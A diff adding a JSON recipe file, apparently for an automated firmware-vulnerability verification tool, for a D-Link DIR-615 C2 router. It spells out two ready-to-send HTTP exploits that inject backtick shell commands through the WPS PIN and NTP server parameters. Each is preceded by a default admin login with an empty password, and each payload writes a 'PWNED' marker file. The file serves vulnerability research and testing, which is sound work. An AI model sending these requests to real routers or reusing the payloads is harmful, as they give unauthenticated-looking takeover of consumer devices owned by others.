@@ -1,0 +1,102 @@
+{
+ "schema": "mango-dynamic-trigger-recipes/1",
+ "target": "D-Link DIR-615 C2 3.03RUB21beta06",
+ "recipes": [
+  {
+   "id": "dir615c2-303-wps-pin-command-injection",
+   "cves": [],
+   "match": {
+    "handler": "sub_411B48",
+    "source_param": "wps_sta_enrollee_pin",
+    "sink": "system",
+    "chain_index": 2
+   },
+   "transport": "http",
+   "request": {
+    "method": "POST",
+    "target": "/set_sta_enrollee_pin.cgi",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "html_response_page=do_wps.asp&html_response_return_page=do_wps.asp&wps_pin_radio=1&btn_connect=Connect&wps_sta_enrollee_pin=%60%2Fbin%2Fecho+PWNED%3E%2Ftmp%2Fd615_wps_marker%60",
+    "port": 80,
+    "executable": true,
+    "raw_http": true,
+    "pre_requests": [
+     {
+      "method": "POST",
+      "path": "/login.cgi",
+      "fields": {
+       "html_response_page": "login.asp",
+       "login_name": "YWRtaW4=",
+       "login_pass": "",
+       "login_n": "YWRtaW4=",
+       "log_pass": "",
+       "graph_id": "",
+       "graph_code": "",
+       "Login": " "
+      },
+      "note": "DIR615C2 admin/empty frontend base64 login"
+     }
+    ]
+   },
+   "evidence": {
+    "type": "marker_file",
+    "path": "/tmp/d615_wps_marker",
+    "expect": "PWNED"
+   },
+   "preconditions": [
+    "admin/empty login via login.cgi previous request",
+    "backtick command substitution in wps_sta_enrollee_pin"
+   ]
+  },
+  {
+   "id": "dir615c2-303-ntp-server-command-injection",
+   "cves": [],
+   "match": {
+    "handler": "sub_411EC4",
+    "source_param": "ntp_server",
+    "sink": "system",
+    "chain_index": 2
+   },
+   "transport": "http",
+   "request": {
+    "method": "POST",
+    "target": "/ntp_sync.cgi",
+    "headers": {
+     "Content-Type": "application/x-www-form-urlencoded"
+    },
+    "body": "html_response_page=tools_time.asp&html_response_return_page=tools_time.asp&ntp_period=60&ntp_server=%60%2Fbin%2Fecho+PWNED%3E%2Ftmp%2Fd615_ntp_marker%60",
+    "port": 80,
+    "executable": true,
+    "raw_http": true,
+    "pre_requests": [
+     {
+      "method": "POST",
+      "path": "/login.cgi",
+      "fields": {
+       "html_response_page": "login.asp",
+       "login_name": "YWRtaW4=",
+       "login_pass": "",
+       "login_n": "YWRtaW4=",
+       "log_pass": "",
+       "graph_id": "",
+       "graph_code": "",
+       "Login": " "
+      },
+      "note": "DIR615C2 admin/empty frontend base64 login"
+     }
+    ]
+   },
+   "evidence": {
+    "type": "marker_file",
+    "path": "/tmp/d615_ntp_marker",
+    "expect": "PWNED"
+   },
+   "preconditions": [
+    "admin/empty login via login.cgi previous request",
+    "backtick command substitution in ntp_server"
+   ]
+  }
+ ]
+}
